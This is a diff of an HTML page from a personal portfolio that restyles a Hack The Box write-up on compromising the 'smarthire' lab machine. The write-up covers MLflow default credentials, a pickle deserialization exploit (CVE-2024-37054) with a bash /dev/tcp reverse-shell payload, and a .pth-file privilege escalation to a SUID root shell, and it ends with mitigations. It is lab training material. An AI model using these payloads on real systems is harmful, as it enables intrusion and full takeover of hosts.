@@ -121,6 +121,51 @@ pre{max-width:100%}
 .container,.card{min-width:0}
 @media(max-width:520px){.hero-in{flex-direction:column;align-items:flex-start}.ach-card{flex:1 1 100%;display:block;max-width:560px}.ach-card img{width:100%;height:auto;margin:0;border:1px solid #2a2a2a;border-radius:6px;box-shadow:none;display:block}
 .ach-badge{width:112px;height:112px}}
+
+.sv-chain{margin:18px 0 6px;border:1px solid #2a2a2a;border-left:3px solid #e74c3c;border-radius:10px;background:#0d0d0d;padding:18px;font-family:'Share Tech Mono',ui-monospace,SFMono-Regular,Menlo,monospace}
+.sv-chain-head{display:flex;justify-content:space-between;align-items:baseline;color:#e74c3c;font-size:13px;letter-spacing:.14em;text-transform:uppercase;margin-bottom:16px}
+.sv-chain-head .sv-brand{color:#5a5a5a;font-size:11px;letter-spacing:.2em}
+.sv-step{display:grid;grid-template-columns:44px 1fr;gap:14px;position:relative;padding-bottom:18px}
+.sv-step:last-child{padding-bottom:4px}
+.sv-step:not(:last-child)::before{content:"";position:absolute;left:21px;top:36px;bottom:4px;width:2px;background:linear-gradient(#e74c3c,#333)}
+.sv-num{width:44px;height:32px;display:grid;place-items:center;border:1px solid #e74c3c;border-radius:6px;color:#e74c3c;font-size:14px;background:rgba(231,76,60,.08)}
+.sv-name{color:#f0f0f0;font-size:13.5px;letter-spacing:.07em;text-transform:uppercase;margin-bottom:4px}
+.sv-name .cve{color:#e74c3c}
+.sv-desc{color:#a8a8a8;font-size:12.5px;line-height:1.55}
+.sv-desc code{color:#d6d6d6;background:#161616;padding:1px 5px;border-radius:4px;font-size:11.5px}
+.sv-table{background:#0d0d0d;width:100%;border-collapse:collapse;margin:10px 0;font-size:13px}
+.sv-table th{color:#e74c3c;font:11px 'Share Tech Mono',ui-monospace,monospace;letter-spacing:.12em;text-transform:uppercase;text-align:left;padding:6px 10px;border-bottom:2px solid #e74c3c}
+.sv-table td{color:#c9c9c9;padding:7px 10px;border-bottom:1px solid #222;vertical-align:top}
+.sv-table td code{color:#d6d6d6;background:#161616;padding:1px 5px;border-radius:4px;font-size:12px}
+.draft-content h3{color:#e74c3c;font:13px 'Share Tech Mono',ui-monospace,monospace;letter-spacing:.12em;text-transform:uppercase;margin:22px 0 8px}
+.draft-content ul{color:#c9c9c9;margin:8px 0 8px 20px}
+.draft-content li{margin:5px 0}
+
+.sv-graph{margin:18px 0 6px;border:1px solid #2a2a2a;border-left:3px solid #e74c3c;border-radius:10px;background:#0d0d0d;padding:18px;font-family:'Share Tech Mono',ui-monospace,SFMono-Regular,Menlo,monospace}
+.sv-graph-head{display:flex;justify-content:space-between;align-items:baseline;color:#e74c3c;font-size:13px;letter-spacing:.14em;text-transform:uppercase;margin-bottom:14px}
+.sv-graph-head .sv-brand{color:#5a5a5a;font-size:11px;letter-spacing:.2em}
+.sv-ascii{margin:0 0 14px;padding:14px 16px;background:#111;border:1px solid #222;border-radius:8px;font:12.5px/1.7 'Share Tech Mono',ui-monospace,SFMono-Regular,Menlo,monospace;color:#f0f0f0;overflow-x:auto;white-space:pre}
+.sv-ascii .e{color:#e74c3c}
+.sv-ascii .dim{color:#5a5a5a}
+.sv-legend{color:#5a5a5a;font-size:11px;letter-spacing:.06em;margin-bottom:14px}
+.sv-d{display:grid;grid-template-columns:34px 1fr;gap:12px;padding:7px 0;border-top:1px solid #1c1c1c}
+.sv-dn{color:#e74c3c;font-size:12px;padding-top:1px}
+.sv-dt{color:#a8a8a8;font-size:12.5px;line-height:1.55}
+.sv-dt code{color:#d6d6d6;background:#161616;padding:1px 5px;border-radius:4px;font-size:11.5px}
+
+.sv-stack{display:none}
+@media(max-width:560px){
+.sv-ascii{display:none}
+.sv-stack{display:block}
+}
+.sv-node{border:1px solid #2a2a2a;border-radius:8px;background:#111;padding:8px 12px;font-size:12.5px;color:#f0f0f0}
+.sv-node .dim{display:block;color:#5a5a5a;font-size:11px;margin-top:2px}
+.sv-edge{color:#e74c3c;font-size:11.5px;padding:5px 0 5px 16px}
+.sv-edge::before{content:"↓";margin-right:8px;color:#e74c3c}
+
+.draft-content pre.term{position:relative}
+.draft-content pre.term code .p{color:#e74c3c;font-weight:700}
+.draft-content pre.term code .c{color:#5a5a5a}
 </style>
   <style>/* ============================================================
    Svfear portfolio — article pages
@@ -1200,20 +1245,51 @@ p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
       <div style="margin-top:10px;color:var(--muted);font-size:14px;">Skills demonstrated: subdomain and web enumeration, vulnerability research against a known CVE, exploitation of an ML platform, Linux privilege escalation.</div>
       <div style="margin-top:10px;color:var(--muted);font-size:14px;"><strong>Proof of work:</strong> solved 18 May 2026, machine rank #630, 845 XP, retired machine. See <a href="https://profile.hackthebox.com/profile/019c50c2-1b66-726c-9c02-517ea6343702" rel="noopener">my Hack The Box profile</a>.</div>
     </div>
-    <pre class="diagram"><span class="dl">ATTACK PATH</span>
-
-  [1] Recon
-      subdomain enumeration
-      │
-      ▼
-  [2] Foothold
-      default MLflow credentials,
-      then unsafe deserialization
-      (CVE-2024-37054)
-      │
-      ▼
-  [3] Root
-      sudo NOPASSWD misconfiguration</pre>
+    <div class="sv-graph" aria-label="Attack path graph">
+<div class="sv-graph-head"><span>Attack path</span><span class="sv-brand">SVFEAR // CHAIN</span></div>
+<pre class="sv-ascii">[smarthire.htb] <span class="dim">:80 nginx web app</span>
+    <span class="e">|</span>
+    <span class="e">|  ffuf vhost fuzzing</span>
+    <span class="e">v</span>
+{models.smarthire.htb} <span class="dim">MLflow 2.14.1 · Basic Auth</span>
+    <span class="e">|</span>
+    <span class="e">|  default credentials admin:password</span>
+    <span class="e">v</span>
+{MLflow artifacts API} <span class="dim">runs + python_model.pkl</span>
+    <span class="e">|</span>
+    <span class="e">|  CVE-2024-37054 · poisoned pickle artifact</span>
+    <span class="e">v</span>
+(svcweb) <span class="dim">shell · uid=1000 · mlflowweb, devs</span>
+    <span class="e">|</span>
+    <span class="e">|  sudo -l · NOPASSWD mlflowctl.py</span>
+    <span class="e">v</span>
+[/opt/tools/mlflow_ctl/plugins/dev] <span class="dim">root:devs · group-writable</span>
+    <span class="e">|</span>
+    <span class="e">|  evil.pth · site.addsitedir() import</span>
+    <span class="e">v</span>
+[/tmp/rootbash] <span class="dim">SUID bash</span>
+    <span class="e">|</span>
+    <span class="e">|  sudo mlflowctl.py status &rarr; /tmp/rootbash -p</span>
+    <span class="e">v</span>
+(root) <span class="dim">root.txt</span></pre>
+<div class="sv-stack">
+<div class="sv-node">[smarthire.htb]<span class="dim">:80 nginx web app</span></div>
+<div class="sv-edge">ffuf vhost fuzzing</div>
+<div class="sv-node">{models.smarthire.htb}<span class="dim">MLflow 2.14.1 · Basic Auth</span></div>
+<div class="sv-edge">default credentials admin:password</div>
+<div class="sv-node">{MLflow artifacts API}<span class="dim">runs + python_model.pkl</span></div>
+<div class="sv-edge">CVE-2024-37054 · poisoned pickle artifact</div>
+<div class="sv-node">(svcweb)<span class="dim">shell · uid=1000 · mlflowweb, devs</span></div>
+<div class="sv-edge">sudo -l · NOPASSWD mlflowctl.py</div>
+<div class="sv-node">[/opt/tools/mlflow_ctl/plugins/dev]<span class="dim">root:devs · group-writable</span></div>
+<div class="sv-edge">evil.pth · site.addsitedir() import</div>
+<div class="sv-node">[/tmp/rootbash]<span class="dim">SUID bash</span></div>
+<div class="sv-edge">sudo mlflowctl.py status → /tmp/rootbash -p</div>
+<div class="sv-node">(root)<span class="dim">root.txt</span></div>
+</div>
+<div class="sv-legend">[host / service] &nbsp; {app / API} &nbsp; (account)</div>
+<div class="sv-d"><div class="sv-dn">01</div><div class="sv-dt">ffuf host-header fuzzing on <code>smarthire.htb</code> finds <code>models.smarthire.htb</code> (401, realm "mlflow"); both hosts go into <code>/etc/hosts</code>.</div></div><div class="sv-d"><div class="sv-dn">02</div><div class="sv-dt">Factory-default <code>admin:password</code> opens the MLflow 2.14.1 UI and REST/artifact API.</div></div><div class="sv-d"><div class="sv-dn">03</div><div class="sv-dt">Replace a run's <code>python_model.pkl</code> with a malicious pickle; <code>/predict</code> loads it &rarr; RCE as <code>svcweb</code>.</div></div><div class="sv-d"><div class="sv-dn">04</div><div class="sv-dt">Egress blocked? Plant an SSH key in <code>/home/svcweb/.ssh/authorized_keys</code> or use a bind shell.</div></div><div class="sv-d"><div class="sv-dn">05</div><div class="sv-dt"><code>sudo -l</code> shows NOPASSWD on <code>/usr/bin/python3.10 /opt/tools/mlflow_ctl/mlflowctl.py</code>.</div></div><div class="sv-d"><div class="sv-dn">06</div><div class="sv-dt"><code>plugins/dev</code> is <code>root:devs</code> + group-writable; <code>site.addsitedir()</code> runs <code>.pth</code> imports as root &rarr; SUID <code>/tmp/rootbash</code> &rarr; root.</div></div>
+</div>
     <div class="card draft-content">
 <p><strong>TL;DR</strong></p>
 <p>Recon &amp; vhost fuzzing (<code>models.smarthire.htb</code>) → Default MLflow credentials (<code>admin:password</code>) → <a href="https://nvd.nist.gov/vuln/detail/CVE-2024-37054" rel="noopener">CVE-2024-37054</a> (Pickle deserialization RCE via poisoned <code>python_model.pkl</code> artifact) → Foothold as <code>svcweb</code> (watching out for egress blocks) → Privilege escalation to <code>root</code> via group-writable Python plugin directory (<code>.pth</code> file injection in <code>mlflowctl.py</code>).</p>
@@ -1224,46 +1300,97 @@ p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
       <div class="draft-content">
 <p><strong>Target:</strong> <code>smarthire.htb</code> (<code>&lt;TARGET_IP&gt;</code>)</p>
 <p>We begin with initial port and service discovery to establish the attack surface. Only <code>SSH</code> (22) and <code>HTTP</code> (80) are exposed, with <code>HTTP</code> served by Nginx. Because modern web applications frequently host internal tools or dashboards on virtual hosts rather than exposing separate ports, we run host-header fuzzing against <code>smarthire.htb</code>:</p>
-<p>```bash</p>
-<pre><code>ffuf -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-20000.txt \</code></pre>
-<p>-u [<a href="http://smarthire.htb](http://smarthire.htb" rel="noopener">http://smarthire.htb](http://smarthire.htb</a>) \</p>
-<p>-H "Host: FUZZ.smarthire.htb" -ac</p>
-<p>The scan surfaces models.smarthire.htb, which returns 401 Unauthorized with WWW-Authenticate: Basic realm="mlflow". Knowing the realm points directly to an MLflow tracking/artifact server behind HTTP Basic Auth. We add both hostnames to /etc/hosts so curl, Python scripts, and browser requests resolve cleanly:Bashecho "&lt;TARGET_IP&gt; smarthire.htb models.smarthire.htb" | sudo tee -a /etc/hosts</p>
-<p>2. MLflow Access (Default Credentials)models.smarthire.htb runs MLflow 2.14.1 protected by HTTP Basic Authentication. Before spending time brute-forcing or hunting for auth bypasses, we check MLflow's documented factory-default credentials (admin:password):Bashcurl -u admin:password [<a href="http://models.smarthire.htb/](http://models.smarthire.htb/" rel="noopener">http://models.smarthire.htb/](http://models.smarthire.htb/</a>)</p>
-<p>The request succeeds, giving us access to both the MLflow web UI and its REST/artifact APIs under <a href="http://models.smarthire.htb/api/2.0/....3." rel="noopener">http://models.smarthire.htb/api/2.0/....3.</a> Initial Foothold: <a href="https://nvd.nist.gov/vuln/detail/CVE-2024-37054" rel="noopener">CVE-2024-37054</a> (Pickle Deserialization RCE)Vulnerability: Insecure pickle deserialization in mlflow.pyfunc.load_model() affecting MLflow versions prior to 2.14.3 (<a href="https://nvd.nist.gov/vuln/detail/CVE-2024-37054" rel="noopener">CVE-2024-37054</a>). Because Python's pickle module executes arbitrary callables defined in __reduce__ when unpickling untrusted data, replacing a model artifact with a crafted pickle payload yields remote code execution when the application loads that model.Why Foothold Can Feel "Stuck" (and How to Unblock It)If the exploit chain stalls during foothold, it usually comes down to one of three things:No MLflow run/artifact exists yet: MLflow only creates a run and artifact directory (.../artifacts/model/python_model.pkl) after a model is actually registered/logged through the app flow.Wrong RUN_ID or experiment ID: Querying the wrong experiment or grabbing an older run points PUT to a path that isn't loaded during /predict.Outbound egress blocks: Even when RCE executes on the target, a reverse shell on an arbitrary port may be dropped by outbound firewall rules—requiring a bind shell, a listener on a commonly allowed port, or SSH key injection into svcweb's .ssh/authorized_keys.Exploitation StepsStep 1: Register and Trigger Model CreationRegister an account on smarthire.htb and upload a training CSV (train.csv with experience and skills columns). The web application uses your company/registration details to create and log the corresponding model in MLflow.Step 2: Query the MLflow API for the run_idQuery the runs search endpoint to pull the latest run_id:Bashcurl -s -u admin:password -X POST [<a href="http://models.smarthire.htb/api/2.0/mlflow/runs/search](http://models.smarthire.htb/api/2.0/mlflow/runs/search" rel="noopener">http://models.smarthire.htb/api/2.0/mlflow/runs/search](http://models.smarthire.htb/api/2.0/mlflow/runs/search</a>) \</p>
-<p>-H "Content-Type: application/json" \</p>
-<p>-d '{"experiment_ids": ["0"], "max_results": 1}' | jq -r '.runs[0].info.run_id'</p>
-<p>(If experiment 0 is empty, list experiments first via the MLflow API to confirm the active experiment_id and run_id.)Step 3: Build the Malicious Pickle (evil.pkl)Create a pickle file whose __reduce__ method invokes os.system with your payload when loaded:Pythonimport pickle, os</p>
-<pre><code>class Shell:
-def __reduce__(self):
-return (os.system, ('bash -c "bash -i &gt;&amp; /dev/tcp/&lt;LHOST&gt;/&lt;LPORT&gt; 0&gt;&amp;1"',))</code></pre>
-<pre><code>with open('evil.pkl', 'wb') as f:
-f.write(pickle.dumps(Shell()))</code></pre>
-<p>Step 4: Overwrite python_model.pkl via the Artifacts APIUpload evil.pkl to replace the legitimate serialized model artifact for &lt;RUN_ID&gt;:Bashcurl -X PUT --data-binary @evil.pkl \</p>
-<p>-H "Content-Type: application/octet-stream" \</p>
-<p>"[<a href="http://admin:password@models.smarthire.htb/api/2.0/mlflow-artifacts/artifacts/0/](http://admin:password@models.smarthire.htb/api/2.0/mlflow-artifacts/artifacts/0/" rel="noopener">http://admin:password@models.smarthire.htb/api/2.0/mlflow-artifacts/artifacts/0/](http://admin:password@models.smarthire.htb/api/2.0/mlflow-artifacts/artifacts/0/</a>)&lt;RUN_ID&gt;/artifacts/model/python_model.pkl"</p>
-<p>Step 5: Trigger Deserialization via /predictSend an authenticated request to /predict on smarthire.htb using your session cookie so the application loads the poisoned model artifact and triggers Shell.__reduce__():Bashcurl -b "session=&lt;YOUR_SESSION_COOKIE&gt;" -X POST [<a href="http://smarthire.htb/predict](http://smarthire.htb/predict" rel="noopener">http://smarthire.htb/predict](http://smarthire.htb/predict</a>)</p>
-<p>Result: Code execution lands as svcweb (uid=1000, member of mlflowweb and devs).4. Lateral Movement &amp; User FlagOnce you have a working shell as svcweb, check your identity, groups, and user flag:Bashid</p>
-<pre><code>cat ~/user.txt</code></pre>
+<pre class="term"><code><span class="p">$</span> ffuf -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-20000.txt \
+  -u http://smarthire.htb \
+  -H "Host: FUZZ.smarthire.htb" -ac</code></pre>
+<p>The scan surfaces <code>models.smarthire.htb</code>, which returns <code>401 Unauthorized</code> with <code>WWW-Authenticate: Basic realm="mlflow"</code>. The realm points directly to an MLflow tracking/artifact server behind HTTP Basic Auth. We add both hostnames to <code>/etc/hosts</code> so curl, Python scripts, and browser requests resolve cleanly:</p>
+<pre class="term"><code><span class="p">$</span> echo "&lt;TARGET_IP&gt; smarthire.htb models.smarthire.htb" | sudo tee -a /etc/hosts</code></pre>
       </div>
     </section>
     <section id="s2" class="card">
       <h2>2. Initial Access</h2>
       <div class="draft-content">
-<pre><code># Flag: [REDACTED]</code></pre>
-<p>If your reverse shell hangs or never connects back due to outbound firewall filtering, pivot immediately to either:SSH key placement: Append your SSH public key to /home/svcweb/.ssh/authorized_keys (if writable) and log in over port 22.Bind shell / alternative port: Test outbound connectivity or bind a local listener if permitted by the environment.5. Privilege Escalation: Python .pth File InjectionVulnerability: sudo misconfiguration allowing passwordless execution of a Python script that adds a group-writable directory to Python's site paths via site.addsitedir().Check sudo privileges as svcweb:Bashsudo -l</p>
+<h3>MLflow access (default credentials)</h3>
+<p><code>models.smarthire.htb</code> runs MLflow 2.14.1 protected by HTTP Basic Authentication. Before spending time brute-forcing or hunting for auth bypasses, we check MLflow's documented factory-default credentials (<code>admin:password</code>):</p>
+<pre class="term"><code><span class="p">$</span> curl -u admin:password http://models.smarthire.htb/</code></pre>
+<p>The request succeeds, giving us access to both the MLflow web UI and its REST/artifact APIs under <code>http://models.smarthire.htb/api/2.0/</code>.</p>
+<h3>Foothold: <a href="https://nvd.nist.gov/vuln/detail/CVE-2024-37054" rel="noopener">CVE-2024-37054</a> (pickle deserialization RCE)</h3>
+<p><strong>Vulnerability:</strong> insecure pickle deserialization in <code>mlflow.pyfunc.load_model()</code> affecting MLflow versions prior to 2.14.3. Because Python's pickle module executes arbitrary callables defined in <code>__reduce__</code> when unpickling untrusted data, replacing a model artifact with a crafted pickle payload yields remote code execution when the application loads that model.</p>
+<p><strong>Why foothold can feel "stuck" (and how to unblock it):</strong> if the exploit chain stalls, it usually comes down to one of three things:</p>
+<ul>
+<li><strong>No MLflow run/artifact exists yet:</strong> MLflow only creates a run and artifact directory (<code>.../artifacts/model/python_model.pkl</code>) after a model is actually registered/logged through the app flow.</li>
+<li><strong>Wrong <code>RUN_ID</code> or experiment ID:</strong> querying the wrong experiment or grabbing an older run points the PUT to a path that isn't loaded during <code>/predict</code>.</li>
+<li><strong>Outbound egress blocks:</strong> even when RCE executes on the target, a reverse shell on an arbitrary port may be dropped by outbound firewall rules, requiring a bind shell, a listener on a commonly allowed port, or SSH key injection into <code>svcweb</code>'s <code>.ssh/authorized_keys</code>.</li>
+</ul>
+<p><strong>Step 1: Register and trigger model creation.</strong> Register an account on <code>smarthire.htb</code> and upload a training CSV (<code>train.csv</code> with experience and skills columns). The web application uses your company/registration details to create and log the corresponding model in MLflow.</p>
+<p><strong>Step 2: Query the MLflow API for the run_id.</strong> Query the runs search endpoint to pull the latest <code>run_id</code>:</p>
+<pre class="term"><code><span class="p">$</span> curl -s -u admin:password -X POST http://models.smarthire.htb/api/2.0/mlflow/runs/search \
+  -H "Content-Type: application/json" \
+  -d '{"experiment_ids": ["0"], "max_results": 1}' | jq -r '.runs[0].info.run_id'</code></pre>
+<p>(If experiment 0 is empty, list experiments first via the MLflow API to confirm the active <code>experiment_id</code> and <code>run_id</code>.)</p>
+<p><strong>Step 3: Build the malicious pickle (evil.pkl).</strong> Create a pickle file whose <code>__reduce__</code> method invokes <code>os.system</code> with your payload when loaded:</p>
+<pre class="term"><code>import pickle, os
+
+class Shell:
+    def __reduce__(self):
+        return (os.system, ('bash -c "bash -i &gt;&amp; /dev/tcp/&lt;LHOST&gt;/&lt;LPORT&gt; 0&gt;&amp;1"',))
+
+with open('evil.pkl', 'wb') as f:
+    f.write(pickle.dumps(Shell()))</code></pre>
+<p><strong>Step 4: Overwrite python_model.pkl via the artifacts API.</strong> Upload <code>evil.pkl</code> to replace the legitimate serialized model artifact for <code>&lt;RUN_ID&gt;</code>:</p>
+<pre class="term"><code><span class="p">$</span> curl -X PUT --data-binary @evil.pkl \
+  -H "Content-Type: application/octet-stream" \
+  "http://admin:password@models.smarthire.htb/api/2.0/mlflow-artifacts/artifacts/0/&lt;RUN_ID&gt;/artifacts/model/python_model.pkl"</code></pre>
+<p><strong>Step 5: Trigger deserialization via /predict.</strong> Send an authenticated request to <code>/predict</code> on <code>smarthire.htb</code> using your session cookie so the application loads the poisoned model artifact and triggers <code>Shell.__reduce__()</code>:</p>
+<pre class="term"><code><span class="p">$</span> curl -b "session=&lt;YOUR_SESSION_COOKIE&gt;" -X POST http://smarthire.htb/predict</code></pre>
+<p><strong>Result:</strong> code execution lands as <code>svcweb</code> (uid=1000, member of <code>mlflowweb</code> and <code>devs</code>).</p>
+<h3>Lateral movement &amp; user flag</h3>
+<p>Once you have a working shell as <code>svcweb</code>, check your identity, groups, and user flag:</p>
+<pre class="term"><code><span class="p">$</span> id
+<span class="p">$</span> cat ~/user.txt</code></pre>
+<pre class="term"><code><span class="c"># Flag: ################</span></code></pre>
+<p>If your reverse shell hangs or never connects back due to outbound firewall filtering, pivot immediately to either:</p>
+<ul>
+<li><strong>SSH key placement:</strong> append your SSH public key to <code>/home/svcweb/.ssh/authorized_keys</code> (if writable) and log in over port 22.</li>
+<li><strong>Bind shell / alternative port:</strong> test outbound connectivity or bind a local listener if permitted by the environment.</li>
+</ul>
       </div>
     </section>
     <section id="s3" class="card">
       <h2>3. Privilege Escalation</h2>
       <div class="draft-content">
-<pre><code># Output: (root) NOPASSWD: /usr/bin/python3.10 /opt/tools/mlflow_ctl/mlflowctl.py *</code></pre>
-<p>Root Cause AnalysisInspecting /opt/tools/mlflow_ctl/mlflowctl.py shows it calls site.addsitedir('/opt/tools/mlflow_ctl/plugins/dev') to load plugins. Checking directory permissions shows /opt/tools/mlflow_ctl/plugins/dev is owned by root:devs with group write permissions (drwxrwxr-x), and svcweb belongs to the devs group.In Python, site.addsitedir() scans the target directory for .pth files. Any line starting with import (or import ...; ...) inside a .pth file is executed immediately by the Python interpreter during startup. Because mlflowctl.py runs as root via sudo, any .pth file placed in plugins/dev/ executes with root privileges.ExploitationPlant a .pth file inside /opt/tools/mlflow_ctl/plugins/dev/ that copies /bin/bash to /tmp/rootbash and sets the SUID bit (chmod +s):Bashecho 'import os; os.system("cp /bin/bash /tmp/rootbash &amp;&amp; chmod +s /tmp/rootbash")' &gt; /opt/tools/mlflow_ctl/plugins/dev/evil.pth</p>
-<p>Trigger mlflowctl.py with sudo:Bashsudo /usr/bin/python3.10 /opt/tools/mlflow_ctl/mlflowctl.py status</p>
-<p>Launch the SUID shell (-p preserves elevated privileges in Bash) and read root.txt:Bash/tmp/rootbash -p</p>
-<pre><code>cat /root/root.txt
-# Flag: [REDACTED]</code></pre>
-<p>Summary of Key CommandsPhaseCommand / TechniquePurposeSubdomain Fuzzingffuf -w ... -u <a href="http://smarthire.htb" rel="noopener">http://smarthire.htb</a> -H "Host: FUZZ.smarthire.htb" -acDiscover models.smarthire.htbMLflow Authcurl -u admin:password <a href="http://models.smarthire.htb/Access" rel="noopener">http://models.smarthire.htb/Access</a> MLflow 2.14.1 UI &amp; APIRun LookupPOST /api/2.0/mlflow/runs/search + jqRetrieve target &lt;RUN_ID&gt;Pickle RCEPUT .../python_model.pkl + POST /predictTrigger <a href="https://nvd.nist.gov/vuln/detail/CVE-2024-37054" rel="noopener">CVE-2024-37054</a> as svcwebPrivesc Checksudo -l → /opt/tools/mlflow_ctl/mlflowctl.pySpot NOPASSWD rule &amp; site.addsitedir()Privesc ExploitWrite .pth in plugins/dev/ → sudo ... mlflowctl.py statusEscalate to root via SUID /tmp/rootbashMitigations &amp; Lessons LearnedEliminate Default Credentials &amp; Restrict Internal APIs: Change default credentials (admin:password) immediately, require strong authentication, and isolate MLflow API/artifact endpoints from untrusted network access.Upgrade Vulnerable MLflow Versions &amp; Avoid Unsafe Deserialization (<a href="https://nvd.nist.gov/vuln/detail/CVE-2024-37054" rel="noopener">CVE-2024-37054</a>): Update MLflow to &gt;= 2.14.3 and avoid deserializing untrusted pickle payloads from user-controllable or API-writable artifact stores.Harden Privileged Python Execution &amp; sudo Rules: Never allow group-write permissions (g+w) on directories passed to site.addsitedir() or sys.path for scripts run as root, and avoid wildcard (*) arguments in sudoers entries.</p>
+<p><strong>Vulnerability:</strong> a sudo misconfiguration allows passwordless execution of a Python script that adds a group-writable directory to Python's site paths via <code>site.addsitedir()</code>.</p>
+<p>Check sudo privileges as <code>svcweb</code>:</p>
+<pre class="term"><code><span class="p">$</span> sudo -l</code></pre>
+<pre class="term"><code><span class="c"># Output: (root) NOPASSWD: /usr/bin/python3.10 /opt/tools/mlflow_ctl/mlflowctl.py *</span></code></pre>
+<h3>Root cause</h3>
+<p>Inspecting <code>/opt/tools/mlflow_ctl/mlflowctl.py</code> shows it calls <code>site.addsitedir('/opt/tools/mlflow_ctl/plugins/dev')</code> to load plugins. The directory is owned by <code>root:devs</code> with group write permissions (<code>drwxrwxr-x</code>), and <code>svcweb</code> belongs to the <code>devs</code> group.</p>
+<p><code>site.addsitedir()</code> scans the target directory for <code>.pth</code> files. Any line starting with <code>import</code> inside a <code>.pth</code> file is executed immediately by the Python interpreter during startup. Because <code>mlflowctl.py</code> runs as root via sudo, any <code>.pth</code> file placed in <code>plugins/dev/</code> executes with root privileges.</p>
+<h3>Exploitation</h3>
+<p>Plant a <code>.pth</code> file inside <code>/opt/tools/mlflow_ctl/plugins/dev/</code> that copies <code>/bin/bash</code> to <code>/tmp/rootbash</code> and sets the SUID bit:</p>
+<pre class="term"><code><span class="p">$</span> echo 'import os; os.system("cp /bin/bash /tmp/rootbash &amp;&amp; chmod +s /tmp/rootbash")' &gt; /opt/tools/mlflow_ctl/plugins/dev/evil.pth</code></pre>
+<p>Trigger <code>mlflowctl.py</code> with sudo:</p>
+<pre class="term"><code><span class="p">$</span> sudo /usr/bin/python3.10 /opt/tools/mlflow_ctl/mlflowctl.py status</code></pre>
+<p>Launch the SUID shell (<code>-p</code> preserves elevated privileges) and read <code>root.txt</code>:</p>
+<pre class="term"><code><span class="p">$</span> /tmp/rootbash -p</code></pre>
+<pre class="term"><code><span class="p">$</span> cat /root/root.txt
+<span class="c"># Flag: ################</span></code></pre>
+<h3>Summary of key commands</h3>
+<table class="sv-table">
+<tr><th>Phase</th><th>Command / technique</th><th>Purpose</th></tr>
+<tr><td>Subdomain fuzzing</td><td><code>ffuf -w ... -u http://smarthire.htb -H "Host: FUZZ.smarthire.htb" -ac</code></td><td>Discover <code>models.smarthire.htb</code></td></tr>
+<tr><td>MLflow auth</td><td><code>curl -u admin:password http://models.smarthire.htb/</code></td><td>Access MLflow 2.14.1 UI &amp; API</td></tr>
+<tr><td>Run lookup</td><td><code>POST /api/2.0/mlflow/runs/search</code> + jq</td><td>Retrieve target <code>&lt;RUN_ID&gt;</code></td></tr>
+<tr><td>Pickle RCE</td><td><code>PUT .../python_model.pkl</code> + <code>POST /predict</code></td><td>Trigger <a href="https://nvd.nist.gov/vuln/detail/CVE-2024-37054" rel="noopener">CVE-2024-37054</a> as <code>svcweb</code></td></tr>
+<tr><td>Privesc check</td><td><code>sudo -l</code> &rarr; <code>/opt/tools/mlflow_ctl/mlflowctl.py</code></td><td>Spot NOPASSWD rule &amp; <code>site.addsitedir()</code></td></tr>
+<tr><td>Privesc exploit</td><td>write <code>.pth</code> in <code>plugins/dev/</code> &rarr; <code>sudo ... mlflowctl.py status</code></td><td>Escalate to root via SUID <code>/tmp/rootbash</code></td></tr>
+</table>
+<h3>Mitigations &amp; lessons learned</h3>
+<ul>
+<li><strong>Eliminate default credentials &amp; restrict internal APIs:</strong> change default credentials (<code>admin:password</code>) immediately, require strong authentication, and isolate MLflow API/artifact endpoints from untrusted network access.</li>
+<li><strong>Upgrade vulnerable MLflow versions &amp; avoid unsafe deserialization (<a href="https://nvd.nist.gov/vuln/detail/CVE-2024-37054" rel="noopener">CVE-2024-37054</a>):</strong> update MLflow to &gt;= 2.14.3 and avoid deserializing untrusted pickle payloads from user-controllable or API-writable artifact stores.</li>
+<li><strong>Harden privileged Python execution &amp; sudo rules:</strong> never allow group-write permissions on directories passed to <code>site.addsitedir()</code> or <code>sys.path</code> for scripts run as root, and avoid wildcard <code>*</code> arguments in sudoers entries.</li>
+</ul>
       </div>
     </section>
     <section id="achievement" class="card">
@@ -1293,4 +1420,4 @@ f.write(pickle.dumps(Shell()))</code></pre>
     </footer>
   </div>
 </body>
-</html>
+  </html>
